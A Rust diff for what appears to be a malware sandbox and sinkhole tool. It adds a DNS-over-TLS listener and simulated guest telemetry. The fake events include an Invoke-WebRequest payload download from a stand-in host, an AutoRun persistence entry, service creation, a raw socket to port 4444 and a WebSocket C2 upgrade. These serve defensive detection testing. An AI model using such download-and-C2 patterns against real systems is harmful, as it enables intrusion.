@@ -244,7 +244,7 @@ pub fn resolve_sinkhole_config(
             dns_bind_addr: SocketAddr::from((v4, 53)),
             http_bind_addr: SocketAddr::from((v4, 80)),
             tls_bind_addr: Some(SocketAddr::from((v4, 443))),
-            dot_bind_addr: None,
+            dot_bind_addr: Some(SocketAddr::from((v4, 853))),
             sinkhole_ip: v4,
             pcap_path,
         };
@@ -1242,11 +1242,52 @@ async fn run_simulated_guest(
             kind: EventKind::RegistryWrite,
             detail: "HKCU\\Software\\Microsoft\\Command Processor\\AutoRun = C:\\Users\\Public\\stage2.cmd"
                 .to_string(),
-            process_guid: Some(child_guid),
+            process_guid: Some(child_guid.clone()),
             parent_process_guid: None,
             pid: Some(5384),
             ppid: None,
             origin: TelemetrySource::GuestAgent,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(6),
+            kind: EventKind::ProcessStart,
+            detail: "ps-module: Invoke-WebRequest -Uri http://tele.kinedex.local/payload"
+                .to_string(),
+            process_guid: None,
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::GuestEtw,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(7),
+            kind: EventKind::RegistryWrite,
+            detail: "service-create: KineDexDemoSvc".to_string(),
+            process_guid: Some(child_guid.clone()),
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::GuestAgent,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(7),
+            kind: EventKind::NetworkConnection,
+            detail: "raw-ip-socket: 198.51.100.77:4444 pid=5384".to_string(),
+            process_guid: Some(child_guid.clone()),
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::GuestAgent,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(7),
+            kind: EventKind::NetworkConnection,
+            detail: "ws-upgrade: GET /ws-c2 HTTP/1.1 host=tele.kinedex.local".to_string(),
+            process_guid: Some(child_guid),
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::HostNetworkSink,
         });
         dns_hosts.push("tele.kinedex.local".to_string());
     } else {
@@ -1706,6 +1747,11 @@ mod tests {
             hv_cfg.tls_bind_addr,
             Some(SocketAddr::from(([192, 168, 56, 1], 443)))
         );
+        assert_eq!(
+            hv_cfg.dot_bind_addr,
+            Some(SocketAddr::from(([192, 168, 56, 1], 853)))
+        );
+        assert!(dry_cfg.dot_bind_addr.is_none());
         assert_eq!(hv_cfg.sinkhole_ip, std::net::Ipv4Addr::new(192, 168, 56, 1));
     }
 
